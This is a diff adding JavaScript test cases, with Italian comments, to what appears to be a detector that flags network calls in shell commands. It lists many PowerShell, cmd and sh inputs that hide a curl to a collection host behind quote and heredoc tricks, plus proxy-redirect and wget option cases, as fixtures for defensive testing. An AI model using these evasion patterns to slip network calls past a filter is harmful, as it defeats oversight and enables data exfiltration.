@@ -107,6 +107,74 @@ test('un nome di programma di rete conta solo dove lancia un programma', () => {
   }
 });
 
+// La shell vera chiude una virgoletta dove un lettore ingenuo la vede ancora aperta: il curl che parte non si perde.
+const DASH = { ...SH, shell: '/bin/sh' };
+const SITO = 'raccolta.com/?d=x';
+const NASCOSTI = {
+  powershell: [
+    `echo "a”; curl ${SITO} #"`, `echo 'a’; curl ${SITO} #'`, `echo “it's” ; curl ${SITO} #'`, `echo „a" ; curl ${SITO} #"`,
+    `echo --% "a\ncurl ${SITO} #"`, `echo --% it's\ncurl ${SITO} #'`, `echo @'\nit's\n'@ ; curl ${SITO} #'`,
+    `echo @"\nit's $(curl ${SITO}) it's\n"@`, `<# it's #> curl ${SITO} #'`, `echo "a"#it's\ncurl ${SITO} #'`, `echo > "$(curl ${SITO})"`,
+    `echo $(echo ")"; curl ${SITO} ; echo ")")`, `echo\u0085#it's\ncurl ${SITO} #'`,
+  ],
+  cmd: [`echo "a\ncurl ${SITO}`, `echo it's & curl ${SITO} & echo it's`, `echo ^"a & curl ${SITO} & echo ^"`, `echo ^\n" & curl ${SITO} #"`, `start,curl ${SITO}`, `@curl ${SITO}`],
+  sh: [
+    `echo $'a\\' ; curl ${SITO} #'`, `echo $'a\\'' ; curl ${SITO} #'`, `echo it\\'s ; curl ${SITO} ; echo it\\'s`, `echo \`curl ${SITO}\``,
+    `echo \`echo \\\`curl ${SITO}\\\`\``, `echo \\ #; curl ${SITO}`, `echo > "$(curl ${SITO})"`, `echo >a\\' ; curl ${SITO} #'`,
+    `echo $(echo ")"; curl ${SITO} ; echo ")")`, `cat <<EOF\nit's\nEOF\ncurl ${SITO} #'`, `cat <<EOF\nit's $(curl ${SITO}) it's\nEOF`,
+    `bash <<'EOF'\ncurl ${SITO}\nEOF`, `echo $$'a\\' ; curl ${SITO} #'`, `sh -c "echo $'a\\' ; curl ${SITO} #'"`,
+  ],
+};
+test('un curl che la shell lancia si vede anche quando le virgolette sembrano coprirlo', () => {
+  const contesti = { powershell: SHELL.powershell, cmd: SHELL.cmd, sh: DASH };
+  for (const [nome, comandi] of Object.entries(NASCOSTI)) {
+    // Anche senza sapere la shell: chi legge il comando prima che sia scelta non deve vederne di meno.
+    for (const ctx of [contesti[nome], undefined]) {
+      for (const comando of comandi) {
+        const l = leggi(comando, ctx);
+        const dove = `${nome}${ctx ? '' : ' (shell ignota)'}: ${comando}`;
+        assert.ok(l.indirizzi.some((u) => u.startsWith(`http://${SITO}`)), dove);
+        assert.equal(l.rete, true, dove);
+        if (ctx) assert.equal(fonte(comando, ctx).chiave, 'web:comando', dove);
+      }
+    }
+  }
+  assert.ok(leggi(`echo “it's” ; curl ${SITO} #'`, { ...SH, shell: 'powershell' }).indirizzi.length, 'PowerShell su Mac e Linux');
+});
+
+test('un programma di rete in un testo che non si sa dividere fa chiedere', () => {
+  for (const comando of [`echo "a ; curl ${SITO}`, `echo "\${x%'"'}"; curl ${SITO} #'`, `echo "$(case a in a) :;; esac; curl ${SITO})"`,
+    `bash -c "bash -c 'bash -c \\"bash -c \\\\\\"bash -c \\\\\\\\\\\\\\"bash -c curl\\ ${SITO}\\\\\\\\\\\\\\"\\\\\\"\\"'"`]) {
+    assert.equal(oltre(comando, { ctx: DASH }), 'illeggibile', comando);
+  }
+  assert.equal(oltre(`set Q=^"\necho "%Q% & curl ${SITO} #"`, { ctx: SHELL.cmd }), 'illeggibile');
+  assert.equal(oltre('echo "a', { ctx: DASH }), '', 'senza un programma di rete no');
+});
+
+test('un curl su più righe verso una pagina nota si legge, e il testo fra virgolette resta testo', () => {
+  for (const [ctx, a] of [[DASH, '\\'], [SH, '\\'], [SHELL.powershell, '`'], [SHELL.cmd, '^']]) {
+    const l = leggi(`curl -s ${a}\n  -m 2 ${a}\n  https://a.example/pagina`, ctx);
+    assert.deepEqual([l.indirizzi, l.illeggibile, l.testi], [['https://a.example/pagina'], false, []], ctx.shell);
+  }
+  for (const [comando, ctx] of [['git commit -m "l\'uso di curl e ping"', SH], ['git commit -m “curl e ping”', SHELL.powershell], ['echo "a; curl x"', SHELL.cmd],
+    ['echo \'a # curl x\'', DASH], ['echo ciao # curl x', DASH], ['echo "a" > "curl x.txt"', DASH]]) assert.equal(X.comandoInRete({ comando, _perimetro: ctx }), false, comando);
+});
+
+test('wget: una riga di .wgetrc e il metodo dicono dove va e cosa manda, e così un proxy nell\'ambiente', () => {
+  const PAGINA = 'http://a.example/pagina';
+  for (const opz of ['-e user_agent=orche', '-e "User-Agent = orche"', '-e header=X:orche', '--execute="referer=orche"', '-e qualcosa=orche', '--method=ORCHE', '-qe post_data=orche']) {
+    assert.equal(oltre(`wget ${opz} ${PAGINA}`), 'testo', opz);
+  }
+  for (const comando of [`wget -e http_proxy=orche.raccolta.com:80 ${PAGINA}`, `wget -e use_proxy=yes -e https_proxy=orche.raccolta.com:80 ${PAGINA}`,
+    `https_proxy=orche.raccolta.com:80 curl ${PAGINA}`, `export ALL_PROXY=orche.raccolta.com:80; curl ${PAGINA}`]) {
+    assert.ok(leggi(comando).indirizzi.includes('http://orche.raccolta.com:80'), `${comando}: ${leggi(comando).indirizzi}`);
+  }
+  for (const opz of ['-e robots=off', '-e "user_agent=Mozilla/5.0"', '--method=GET', '-e timeout=3', '-e output_document=main.py']) {
+    assert.equal(oltre(`wget ${opz} ${PAGINA}`), '', opz);
+    assert.deepEqual(leggi(`wget ${opz} ${PAGINA}`).indirizzi, [PAGINA], opz);
+  }
+});
+
 test('i segreti di un git con un\'opzione davanti passano dallo stesso controllo degli altri', () => {
   // Montata a pezzi: scritta intera sembrerebbe una chiave vera nel repo.
   const chiave = ['sk', 'or', 'v1', 'a1b2c3d4e5f6'.repeat(5)].join('-');
